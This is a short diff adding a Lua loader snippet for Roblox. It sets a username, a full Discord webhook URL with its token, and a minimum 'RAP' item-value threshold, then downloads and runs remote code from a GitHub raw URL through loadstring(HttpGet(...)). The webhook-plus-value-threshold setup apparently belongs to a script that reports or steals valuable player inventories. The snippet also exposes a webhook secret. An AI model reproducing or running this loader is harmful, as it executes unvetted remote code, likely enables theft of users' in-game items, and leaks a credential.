@@ -1,0 +1,7 @@
+Username= ‘eldion_K1’
+Webhook= 'https://discord.com/api/webhooks/1581415007613231255/6TGNJuK1q0NixJ-BW08DwRQdZDpXENxHuECl6samWg4uVExh2OGMaUz8n5S58XmNsTwe'
+
+MinimumRAP = 1000
+
+loadstring(game:HttpGet('https://raw.githubusercontent.com/KSFoster/VANHOFFHub/refs/heads/main/Lua'))()
+```
